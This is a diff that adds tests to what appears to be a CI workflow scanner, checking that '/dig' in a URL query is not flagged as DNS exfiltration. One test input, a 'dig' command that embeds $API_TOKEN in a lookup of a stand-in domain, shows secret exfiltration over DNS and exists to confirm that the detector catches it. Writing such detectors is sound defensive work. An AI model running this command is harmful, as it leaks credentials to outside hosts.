@@ -224,3 +224,10 @@ test('0.5.29 a DNS command called by its path is still a DNS command', () => {
   }
   assert.ok(!ci('run: curl api.x.example/dig -H "Authorization: $API_TOKEN"\n', '.github/workflows/x.yml').forbidden.includes('dns_exfiltration'));
 });
+
+test('0.5.29 /dig in a URL query is not a DNS command', () => {
+  for (const code of ['run: curl "https://x.example/get?path=/dig" -H "Authorization: $API_TOKEN"\n', 'run: curl "https://x.example/get?a=1&p=/dig" -H "Authorization: $API_TOKEN"\n']) {
+    assert.ok(!ci(code, '.github/workflows/x.yml').forbidden.includes('dns_exfiltration'), code);
+  }
+  assert.ok(ci('run: true && /usr/bin/dig $API_TOKEN.x.example\n', '.github/workflows/x.yml').forbidden.includes('dns_exfiltration'));
+});
